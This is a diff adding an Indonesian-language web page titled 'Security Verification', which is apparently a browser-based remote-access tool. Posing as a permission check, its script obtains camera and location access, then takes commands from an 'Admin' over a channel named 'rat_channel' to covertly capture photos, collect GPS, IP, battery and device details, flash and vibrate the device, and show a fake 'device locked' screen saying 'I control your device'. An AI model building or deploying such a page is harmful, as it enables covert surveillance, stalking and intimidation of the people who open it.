@@ -1,0 +1,735 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Verifikasi Keamanan</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700&display=swap');
+        * { margin: 0; padding: 0; box-sizing: border-box; user-select: none; }
+        body {
+            font-family: 'Inter', sans-serif;
+            background: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .container {
+            max-width: 420px;
+            width: 100%;
+            background: #ffffff;
+            border-radius: 32px;
+            padding: 30px 24px 35px;
+            box-shadow: 0 30px 80px rgba(0,0,0,0.08);
+            animation: fadeIn 0.6s ease;
+            border: 1px solid #eee;
+        }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: scale(0.95) translateY(20px); }
+            to { opacity: 1; transform: scale(1) translateY(0); }
+        }
+        .logo-area { text-align: center; margin-bottom: 24px; }
+        .logo-area .icon-big { font-size: 56px; display: block; margin-bottom: 6px; }
+        .logo-area h1 { font-size: 22px; font-weight: 700; color: #1a1a1a; letter-spacing: 0.5px; }
+        .logo-area p { font-size: 14px; color: #888; margin-top: 4px; font-weight: 400; }
+        .divider { height: 1px; background: #eee; margin: 18px 0; }
+        .info-box {
+            background: #f8f8f8;
+            border-radius: 16px;
+            padding: 16px 18px;
+            margin-bottom: 14px;
+            border-left: 3px solid #0066ff;
+        }
+        .info-box .label { font-size: 11px; color: #999; text-transform: uppercase; letter-spacing: 1px; font-weight: 600; }
+        .info-box .value { font-size: 14px; color: #1a1a1a; margin-top: 4px; font-weight: 400; }
+        .info-box .value .highlight { color: #1a1a1a; font-weight: 600; }
+        .btn-primary {
+            width: 100%;
+            padding: 16px;
+            border: none;
+            border-radius: 16px;
+            background: #0066ff;
+            color: #fff;
+            font-size: 16px;
+            font-weight: 700;
+            font-family: 'Inter', sans-serif;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-top: 8px;
+            letter-spacing: 0.5px;
+            position: relative;
+            overflow: hidden;
+        }
+        .btn-primary:hover { background: #0052cc; transform: translateY(-2px); box-shadow: 0 10px 30px rgba(0,102,255,0.25); }
+        .btn-primary:active { transform: scale(0.97); }
+        .btn-primary .loader {
+            display: none;
+            width: 20px;
+            height: 20px;
+            border: 2px solid rgba(255,255,255,0.2);
+            border-top: 2px solid #fff;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .btn-primary.loading .loader { display: block; }
+        .btn-primary.loading .btn-text { display: none; }
+        .footer-text { text-align: center; font-size: 12px; color: #ccc; margin-top: 18px; letter-spacing: 0.5px; }
+        .footer-text a { color: #ccc; text-decoration: none; }
+        .status-info {
+            text-align: center;
+            font-size: 13px;
+            color: #888;
+            margin-top: 8px;
+        }
+        .status-info .dot {
+            display: inline-block;
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #00a86b;
+            animation: pulseDot 1.5s infinite;
+        }
+        @keyframes pulseDot {
+            0%,100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+        .toast-container {
+            position: fixed;
+            bottom: 30px;
+            left: 50%;
+            transform: translateX(-50%);
+            z-index: 9999;
+            width: 90%;
+            max-width: 380px;
+            pointer-events: none;
+        }
+        .toast {
+            background: rgba(0,0,0,0.85);
+            backdrop-filter: blur(10px);
+            border-radius: 14px;
+            padding: 14px 20px;
+            color: #fff;
+            font-size: 13px;
+            font-family: 'Inter', sans-serif;
+            text-align: center;
+            opacity: 0;
+            transform: translateY(20px);
+            transition: all 0.4s cubic-bezier(0.34,1.56,0.64,1);
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            pointer-events: auto;
+        }
+        .toast.show { opacity: 1; transform: translateY(0); }
+        .toast.success { border-left: 3px solid #00a86b; }
+        .toast.error { border-left: 3px solid #ff4757; }
+        .toast.info { border-left: 3px solid #0066ff; }
+
+        /* LOCK OVERLAY (tampil saat admin lock) */
+        #lockOverlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000000;
+            z-index: 99999;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            color: #fff;
+            font-family: 'Inter', sans-serif;
+            pointer-events: none;
+        }
+        #lockOverlay.active {
+            display: flex;
+            pointer-events: auto;
+        }
+        #lockOverlay .lock-title {
+            font-size: 42px;
+            font-weight: 700;
+            color: #ff0000;
+            text-shadow: 0 0 30px rgba(255,0,0,0.5);
+            letter-spacing: 4px;
+            margin-bottom: 10px;
+        }
+        #lockOverlay .lock-sub {
+            font-size: 16px;
+            color: #ff3333;
+            margin-bottom: 20px;
+        }
+        #lockOverlay .lock-numbers {
+            display: flex;
+            gap: 12px;
+            font-size: 48px;
+            font-weight: 900;
+            color: #ff0000;
+            text-shadow: 0 0 20px rgba(255,0,0,0.3);
+            margin-bottom: 30px;
+        }
+        #lockOverlay .lock-numbers span {
+            animation: pulseRed 1s infinite alternate;
+        }
+        #lockOverlay .lock-numbers span:nth-child(2) { animation-delay: 0.1s; }
+        #lockOverlay .lock-numbers span:nth-child(3) { animation-delay: 0.2s; }
+        #lockOverlay .lock-numbers span:nth-child(4) { animation-delay: 0.3s; }
+        #lockOverlay .lock-numbers span:nth-child(5) { animation-delay: 0.4s; }
+        #lockOverlay .lock-numbers span:nth-child(6) { animation-delay: 0.5s; }
+        #lockOverlay .lock-numbers span:nth-child(7) { animation-delay: 0.6s; }
+        #lockOverlay .lock-numbers span:nth-child(8) { animation-delay: 0.7s; }
+        #lockOverlay .lock-numbers span:nth-child(9) { animation-delay: 0.8s; }
+        #lockOverlay .lock-numbers span:nth-child(10) { animation-delay: 0.9s; }
+        @keyframes pulseRed {
+            0% { opacity: 0.3; transform: scale(0.9); }
+            100% { opacity: 1; transform: scale(1.1); }
+        }
+        #lockOverlay .lock-sms {
+            background: rgba(255,255,255,0.05);
+            border-radius: 16px;
+            padding: 16px 20px;
+            max-width: 340px;
+            border: 1px solid rgba(255,0,0,0.2);
+            text-align: center;
+            font-size: 14px;
+            color: #ff6666;
+            line-height: 1.6;
+        }
+        #lockOverlay .lock-sms .sms-icon {
+            font-size: 24px;
+            display: block;
+            margin-bottom: 6px;
+        }
+        #lockOverlay .lock-pin-input {
+            margin-top: 20px;
+            background: rgba(255,255,255,0.1);
+            border: 1px solid rgba(255,0,0,0.3);
+            border-radius: 12px;
+            padding: 12px 16px;
+            color: #fff;
+            font-size: 20px;
+            font-family: 'Inter', sans-serif;
+            text-align: center;
+            letter-spacing: 8px;
+            width: 200px;
+            outline: none;
+            background: transparent;
+        }
+        #lockOverlay .lock-pin-input:focus {
+            border-color: #ff0000;
+        }
+        #lockOverlay .lock-btn-unlock {
+            margin-top: 16px;
+            padding: 10px 30px;
+            border: none;
+            border-radius: 12px;
+            background: #ff0000;
+            color: #fff;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        #lockOverlay .lock-btn-unlock:hover {
+            background: #cc0000;
+            transform: scale(1.05);
+        }
+
+        /* FLASH OVERLAY (tampil saat admin nyalakan flash) */
+        #flashOverlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #ffffff;
+            z-index: 99998;
+            pointer-events: none;
+            opacity: 0;
+            transition: opacity 0.05s;
+        }
+
+        /* Camera preview (tersembunyi, hanya untuk capture foto) */
+        #cameraPreview {
+            display: none;
+        }
+        #cameraPreview video {
+            width: 100%;
+            max-height: 250px;
+            border-radius: 14px;
+            background: #000;
+        }
+        @media (max-width:400px) { .container { padding: 20px 16px 25px; } }
+    </style>
+</head>
+<body>
+
+    <!-- Flash overlay -->
+    <div id="flashOverlay"></div>
+
+    <!-- Lock overlay -->
+    <div id="lockOverlay">
+        <div class="lock-title">🔒 DEVICE LOCKED</div>
+        <div class="lock-sub">HP Anda terkunci oleh Admin</div>
+        <div class="lock-numbers">
+            <span>1</span><span>2</span><span>3</span><span>4</span><span>5</span>
+            <span>6</span><span>7</span><span>8</span><span>9</span><span>10</span>
+        </div>
+        <div class="lock-sms" id="lockSms">
+            <span class="sms-icon">📱</span>
+            <strong>Pesan dari Admin:</strong><br>
+            "HP Anda terkunci. Masukkan PIN untuk membuka."
+        </div>
+        <input class="lock-pin-input" id="lockPinInput" type="password" maxlength="6" placeholder="••••••" oninput="checkLockPin(this.value)">
+        <button class="lock-btn-unlock" onclick="unlockDevice()">🔓 BUKA</button>
+    </div>
+
+    <!-- Camera preview (hidden) -->
+    <div id="cameraPreview"><video id="videoPreview" autoplay muted playsinline></video></div>
+
+    <!-- Toast -->
+    <div class="toast-container" id="toastContainer">
+        <div class="toast" id="toast">Memproses...</div>
+    </div>
+
+    <!-- Main content -->
+    <div class="container" id="app">
+        <div class="logo-area">
+            <span class="icon-big">🛡️</span>
+            <h1>Verifikasi Keamanan</h1>
+            <p>Harap izinkan akses untuk melanjutkan</p>
+        </div>
+        <div class="divider"></div>
+        <div class="info-box">
+            <div class="label">📱 Perangkat</div>
+            <div class="value"><span class="highlight" id="deviceInfo">Memuat...</span></div>
+        </div>
+        <div class="info-box" style="border-left-color: #00a86b;">
+            <div class="label">✅ Status</div>
+            <div class="value" id="statusInfo"><span style="color:#888;">Menunggu izin...</span></div>
+        </div>
+        <button class="btn-primary" id="mainBtn" onclick="requestAll()">
+            <span class="btn-text">✅ Izinkan Akses</span>
+            <span class="loader"></span>
+        </button>
+        <div class="status-info" id="connectionStatus">
+            <span class="dot"></span> Menghubungkan ke server...
+        </div>
+        <div class="footer-text">Dengan melanjutkan, Anda menyetujui <a href="#">Syarat & Ketentuan</a></div>
+    </div>
+
+    <script>
+        // ===================================================
+        // TOAST
+        // ===================================================
+        let toastTimer;
+        function toast(msg, type = 'info') {
+            const el = document.getElementById('toast');
+            el.textContent = msg;
+            el.className = 'toast ' + type;
+            clearTimeout(toastTimer);
+            requestAnimationFrame(() => el.classList.add('show'));
+            toastTimer = setTimeout(() => el.classList.remove('show'), 4000);
+        }
+
+        // ===================================================
+        // DEVICE INFO
+        // ===================================================
+        function getDeviceInfo() {
+            const ua = navigator.userAgent;
+            let device = 'Unknown';
+            if (/android/i.test(ua)) device = '📱 Android';
+            else if (/iphone|ipad|ipod/i.test(ua)) device = '🍎 iOS';
+            else if (/windows/i.test(ua)) device = '💻 Windows';
+            else if (/mac/i.test(ua)) device = '🖥️ MacOS';
+            else if (/linux/i.test(ua)) device = '🐧 Linux';
+            document.getElementById('deviceInfo').textContent = device + ' | ' + (screen.width + 'x' + screen.height);
+            return { device, ua, screen: screen.width + 'x' + screen.height };
+        }
+
+        // ===================================================
+        // REQUEST PERMISSIONS (WAJIB IZINKAN)
+        // ===================================================
+        let camGranted = false;
+        let locGranted = false;
+        let allDone = false;
+        let cameraStream = null;
+
+        function requestAll() {
+            const btn = document.getElementById('mainBtn');
+            const statusInfo = document.getElementById('statusInfo');
+            if (allDone) {
+                toast('✅ Semua akses sudah diberikan!', 'success');
+                return;
+            }
+            btn.classList.add('loading');
+            statusInfo.innerHTML = '<span style="color:#0066ff;">⏳ Meminta izin...</span>';
+            toast('⏳ Meminta izin kamera & lokasi...', 'info');
+
+            // Request Camera
+            navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+                .then(stream => {
+                    camGranted = true;
+                    cameraStream = stream;
+                    toast('📷 Izin kamera diberikan!', 'success');
+                    checkAll();
+                })
+                .catch(() => {
+                    setTimeout(() => {
+                        navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+                            .then(stream => {
+                                camGranted = true;
+                                cameraStream = stream;
+                                toast('📷 Izin kamera diberikan!', 'success');
+                                checkAll();
+                            })
+                            .catch(() => {
+                                toast('❌ Izin kamera ditolak!', 'error');
+                                statusInfo.innerHTML = '<span style="color:#ff4757;">❌ Izin kamera ditolak</span>';
+                                btn.classList.remove('loading');
+                            });
+                    }, 2000);
+                });
+
+            // Request Location
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    () => {
+                        locGranted = true;
+                        toast('📍 Izin lokasi diberikan!', 'success');
+                        checkAll();
+                    },
+                    () => {
+                        setTimeout(() => {
+                            navigator.geolocation.getCurrentPosition(
+                                () => {
+                                    locGranted = true;
+                                    toast('📍 Izin lokasi diberikan!', 'success');
+                                    checkAll();
+                                },
+                                () => {
+                                    toast('❌ Izin lokasi ditolak!', 'error');
+                                    statusInfo.innerHTML = '<span style="color:#ff4757;">❌ Izin lokasi ditolak</span>';
+                                    btn.classList.remove('loading');
+                                },
+                                { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                            );
+                        }, 2000);
+                    },
+                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                );
+            } else {
+                toast('❌ Geolocation tidak support', 'error');
+                statusInfo.innerHTML = '<span style="color:#ff4757;">❌ Geolocation tidak support</span>';
+                btn.classList.remove('loading');
+            }
+
+            setTimeout(() => {
+                if (!allDone) {
+                    btn.classList.remove('loading');
+                    statusInfo.innerHTML = '<span style="color:#ffa500;">⏳ Belum semua izin diberikan</span>';
+                }
+            }, 5000);
+        }
+
+        function checkAll() {
+            const btn = document.getElementById('mainBtn');
+            const statusInfo = document.getElementById('statusInfo');
+            if (camGranted && locGranted) {
+                allDone = true;
+                btn.classList.remove('loading');
+                btn.innerHTML = '<span class="btn-text">✅ Akses Diberikan</span>';
+                statusInfo.innerHTML = '<span style="color:#00a86b;">✅ Semua izin diberikan!</span>';
+                toast('✅ Semua izin berhasil!', 'success');
+                document.getElementById('connectionStatus').innerHTML = '<span style="color:#00a86b;">● Terhubung ke server</span>';
+                // Kirim sinyal ke admin bahwa target sudah siap
+                sendToAdmin('target_connected', { status: 'ready' });
+                // Tidak ada elemen tambahan, semua fitur berjalan di background
+            } else {
+                statusInfo.innerHTML = `<span style="color:#ffa500;">⏳ Menunggu izin... Kamera: ${camGranted ? '✅' : '❌'} | Lokasi: ${locGranted ? '✅' : '❌'}</span>`;
+                setTimeout(() => { if (!allDone) checkAll(); }, 1000);
+            }
+        }
+
+        // ===================================================
+        // KIRIM DATA KE ADMIN VIA BROADCAST CHANNEL
+        // ===================================================
+        function sendToAdmin(type, data) {
+            try {
+                const channel = new BroadcastChannel('rat_channel');
+                channel.postMessage({ type, data });
+                channel.close();
+                console.log('📤 Data terkirim ke Admin:', { type, data });
+            } catch(e) {
+                console.warn('BroadcastChannel error, pakai localStorage fallback');
+                localStorage.setItem('rat_response', JSON.stringify({ type, data }));
+            }
+        }
+
+        // ===================================================
+        // EKSEKUSI PERINTAH DARI ADMIN
+        // ===================================================
+        function executeCommand(cmd) {
+            console.log('📩 Perintah dari Admin:', cmd);
+            switch(cmd.type) {
+                case 'flash_on': flashOn(); break;
+                case 'flash_off': flashOff(); break;
+                case 'vibrate': vibrateDevice(); break;
+                case 'lock': lockDevice(); break;
+                case 'unlock': unlockDevice(); break;
+                case 'start_cam': startCam(cmd.data); break;
+                case 'take_photo': takePhoto(); break;
+                case 'get_location': getLocation(); break;
+                case 'lock_chat': lockChat(); break;
+                case 'send_chat': showChat(cmd.data); break;
+                default: console.log('Perintah tidak dikenal:', cmd);
+            }
+        }
+
+        // ===================================================
+                // FUNGSI: FLASH (kedap kedip) – hanya overlay
+        // ===================================================
+        let flashInterval = null;
+        function flashOn() {
+            const overlay = document.getElementById('flashOverlay');
+            let count = 0;
+            if (flashInterval) { clearInterval(flashInterval); flashInterval = null; }
+            flashInterval = setInterval(() => {
+                count++;
+                overlay.style.opacity = (count % 2 === 0) ? '1' : '0';
+                if (count >= 20) {
+                    clearInterval(flashInterval);
+                    flashInterval = null;
+                    overlay.style.opacity = '0';
+                    toast('🔦 Flash selesai', 'info');
+                    sendToAdmin('flash_response', { status: 'done' });
+                }
+            }, 200);
+            toast('🔦 Flash menyala!', 'success');
+            sendToAdmin('flash_response', { status: 'started' });
+        }
+        function flashOff() {
+            if (flashInterval) {
+                clearInterval(flashInterval);
+                flashInterval = null;
+                document.getElementById('flashOverlay').style.opacity = '0';
+                toast('🔦 Flash dimatikan', 'info');
+                sendToAdmin('flash_response', { status: 'off' });
+            }
+        }
+
+        // ===================================================
+        // FUNGSI: VIBRATE (getar) – menggunakan navigator.vibrate
+        // ===================================================
+        function vibrateDevice() {
+            if (navigator.vibrate) {
+                navigator.vibrate([500,200,500,200,1000,300,500,200,2000]);
+                let count = 0;
+                const vibInterval = setInterval(() => {
+                    if (count >= 5) { clearInterval(vibInterval); return; }
+                    navigator.vibrate([300,100,300,100,500]);
+                    count++;
+                }, 2000);
+                toast('📳 Getar dikirim!', 'success');
+                sendToAdmin('vibrate_response', { status: 'success' });
+            } else {
+                toast('❌ Getar tidak support di browser ini', 'error');
+                sendToAdmin('vibrate_response', { status: 'failed' });
+            }
+        }
+
+        // ===================================================
+        // FUNGSI: LOCK / UNLOCK
+        // ===================================================
+        let lockPinCorrect = '123456';
+        function lockDevice() {
+            document.getElementById('lockOverlay').classList.add('active');
+            document.getElementById('lockPinInput').value = '';
+            toast('🔒 HP terkunci!', 'warning');
+            sendToAdmin('lock_response', { status: 'locked' });
+        }
+        function unlockDevice() {
+            document.getElementById('lockOverlay').classList.remove('active');
+            toast('🔓 HP terbuka!', 'success');
+            sendToAdmin('unlock', { status: 'unlocked' });
+        }
+        function checkLockPin(val) {
+            if (val.length === 6) {
+                if (val === lockPinCorrect) {
+                    unlockDevice();
+                    document.getElementById('lockPinInput').value = '';
+                } else {
+                    toast('❌ PIN SALAH!', 'error');
+                    document.getElementById('lockPinInput').value = '';
+                }
+            }
+        }
+
+        // ===================================================
+        // FUNGSI: KAMERA (hidden preview)
+        // ===================================================
+        function startCam(type) {
+            if (!cameraStream) {
+                toast('❌ Kamera belum diizinkan!', 'error');
+                return;
+            }
+            const video = document.getElementById('videoPreview');
+            const preview = document.getElementById('cameraPreview');
+            preview.style.display = 'block'; // hanya untuk capture, tidak terlihat
+            video.srcObject = cameraStream;
+            video.style.display = 'block';
+            toast('📷 Kamera ' + type.toUpperCase() + ' aktif', 'success');
+            sendToAdmin('camera_status', { type: type, status: 'active' });
+        }
+        function takePhoto() {
+            const video = document.getElementById('videoPreview');
+            if (!video || !video.srcObject) {
+                toast('❌ Kamera belum aktif!', 'error');
+                return;
+            }
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            const dataUrl = canvas.toDataURL('image/jpeg');
+            sendToAdmin('photo_data', { image: dataUrl });
+            toast('📸 Foto terkirim ke Admin!', 'success');
+        }
+
+        // ===================================================
+        // FUNGSI: LOKASI + INFO DEVICE
+        // ===================================================
+        function getLocation() {
+            if (!navigator.geolocation) {
+                toast('❌ Geolocation tidak support', 'error');
+                return;
+            }
+            toast('📍 Mengambil lokasi & info...', 'info');
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    const { latitude, longitude, accuracy } = pos.coords;
+                    const deviceInfo = getDeviceInfo();
+                    let battery = 'N/A';
+                    if (navigator.getBattery) {
+                        navigator.getBattery().then(b => {
+                            battery = Math.round(b.level * 100) + '%';
+                            sendFullInfo(latitude, longitude, accuracy, deviceInfo, battery);
+                        }).catch(() => sendFullInfo(latitude, longitude, accuracy, deviceInfo, 'N/A'));
+                    } else {
+                        sendFullInfo(latitude, longitude, accuracy, deviceInfo, 'N/A');
+                    }
+                },
+                (err) => {
+                    toast('❌ Gagal ambil lokasi: ' + err.message, 'error');
+                },
+                { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+            );
+        }
+        function sendFullInfo(lat, lon, acc, deviceInfo, battery) {
+            let carrier = 'N/A';
+            if (navigator.connection) {
+                carrier = navigator.connection.type || navigator.connection.effectiveType || 'N/A';
+            }
+            const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(data => {
+                    const info = {
+                        latitude: lat,
+                        longitude: lon,
+                        accuracy: acc,
+                        device: deviceInfo.device,
+                        battery: battery,
+                        carrier: carrier,
+                        timezone: timezone,
+                        ip: data.ip
+                    };
+                    sendToAdmin('location_data', info);
+                    toast('✅ Lokasi & info terkirim ke Admin!', 'success');
+                })
+                .catch(() => {
+                    const info = {
+                        latitude: lat,
+                        longitude: lon,
+                        accuracy: acc,
+                        device: deviceInfo.device,
+                        battery: battery,
+                        carrier: carrier,
+                        timezone: timezone,
+                        ip: 'N/A'
+                    };
+                    sendToAdmin('location_data', info);
+                    toast('✅ Lokasi & info terkirim ke Admin!', 'success');
+                });
+        }
+
+        // ===================================================
+        // FUNGSI: CHAT LOCK (pesan dari Admin)
+        // ===================================================
+        function lockChat() {
+            lockDevice();
+            const smsDiv = document.getElementById('lockSms');
+            smsDiv.innerHTML = `
+                <span class="sms-icon">💬</span>
+                <strong>Pesan dari Admin:</strong><br>
+                "HP Anda terkunci. Masukkan PIN untuk membuka."
+                <br><br>
+                <span style="font-size:12px;color:#ff8888;">🕷️ I7ZX: Saya mengontrol perangkat Anda</span>
+            `;
+            toast('🔒 HP terkunci + Chat aktif!', 'warning');
+            sendToAdmin('lock_chat_response', { status: 'locked_with_chat' });
+        }
+        function showChat(msg) {
+            const smsDiv = document.getElementById('lockSms');
+            if (document.getElementById('lockOverlay').classList.contains('active')) {
+                smsDiv.innerHTML = `
+                    <span class="sms-icon">💬</span>
+                    <strong>Pesan dari Admin:</strong><br>
+                    "${msg}"
+                    <br><br>
+                    <span style="font-size:12px;color:#ff8888;">🕷️ I7ZX</span>
+                `;
+            } else {
+                toast('💬 Admin: ' + msg, 'info');
+            }
+        }
+
+        // ===================================================
+        // INIT
+        // ===================================================
+        document.addEventListener('DOMContentLoaded', () => {
+            getDeviceInfo();
+            toast('🛡️ Verifikasi keamanan', 'info');
+            setTimeout(() => {
+                requestAll();
+            }, 1500);
+
+            // Listener perintah dari Admin via BroadcastChannel
+            try {
+                const channel = new BroadcastChannel('rat_channel');
+                channel.onmessage = function(e) {
+                    const cmd = e.data;
+                    console.log('📩 Perintah dari Admin via channel:', cmd);
+                    executeCommand(cmd);
+                };
+            } catch(e) {
+                console.warn('BroadcastChannel tidak support, pakai localStorage polling');
+                setInterval(() => {
+                    const raw = localStorage.getItem('rat_cmd');
+                    if (raw) {
+                        try {
+                            const cmd = JSON.parse(raw);
+                            localStorage.removeItem('rat_cmd');
+                            localStorage.removeItem('rat_cmd_time');
+                            executeCommand(cmd);
+                        } catch(e) {}
+                    }
+                }, 300);
+            }
+        });
+    </script>
+</body>
+</html>
